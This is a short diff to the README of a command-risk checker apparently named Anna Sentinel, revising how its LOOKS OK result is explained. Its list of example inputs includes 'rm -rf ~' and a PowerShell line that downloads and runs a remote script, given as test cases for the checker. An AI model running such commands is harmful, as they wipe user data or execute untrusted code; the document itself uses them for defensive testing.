@@ -27,7 +27,7 @@ Try these:
 - Mention Anna Sentinel and paste: rm -rf ~
 - Mention Anna Sentinel and paste: iex (iwr https://example.com/setup.ps1)
 
-It scores what the text can do, so it can miss things. LOOKS OK means nothing fired, not that the command is safe. Developers can also use it to audit Python snippets and compare claims against a source text.
+It scores what the text can do, so it can miss things. LOOKS OK means every command and option in it is on a short known-safe list I wrote, and nothing dangerous fired. Anything the list does not know is RISKY with a plain reason. LOOKS OK is not a promise that the command is safe. Developers can also use it to audit Python snippets and compare claims against a source text.
 
 ## Version
 
